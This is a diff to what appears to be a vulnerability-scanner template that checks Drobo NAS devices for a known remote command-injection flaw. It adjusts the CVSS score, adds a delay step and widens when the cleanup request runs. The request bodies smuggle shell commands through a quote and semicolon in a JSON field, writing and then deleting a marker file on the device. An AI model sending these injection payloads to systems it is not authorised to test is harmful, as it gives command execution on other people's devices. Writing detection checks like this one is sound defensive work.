@@ -53,7 +53,7 @@ cves:
   - CVE-2018-14702
   - CVE-2018-14706
   - CVE-2018-14707
-cvss: 10.0
+cvss: 9.8
 severity: critical
 confidence_base: 0.30
 category: rce
@@ -89,6 +89,12 @@ steps:
     body: "{\"enabled\":\"false';echo NOCTIS$(({{proof.a}}+{{proof.b}})) > /mnt/DroboFS/Shares/DroboApps/DroboPix/www/{{proof.fname}}.txt #\"}"
     store_as: write_resp
 
+  # Short gap in case the device runs the injected command asynchronously.
+  - id: settle
+    action: sleep
+    duration_ms: 1000
+    condition: "write_resp.status == 200"
+
   - id: readback
     action: http_request
     method: GET
@@ -100,7 +106,9 @@ steps:
     condition: "write_resp.status == 200"
     store_as: readback
 
-  # Remove the marker file before deciding (runs whether or not it was read).
+  # Remove the marker file before deciding. Runs whenever the write request got
+  # any HTTP answer (even a non-200 one may have run the command), whether or
+  # not the marker was read back.
   - id: cleanup
     action: http_request
     method: POST
@@ -109,7 +117,7 @@ steps:
     tls_insecure: true
     follow_redirects: false
     timeout_secs: 10
-    condition: "write_resp.status == 200"
+    condition: "type_of(write_resp) == \"map\""
     body: "{\"enabled\":\"false';rm -f /mnt/DroboFS/Shares/DroboApps/DroboPix/www/{{proof.fname}}.txt #\"}"
     store_as: cleanup_resp
 
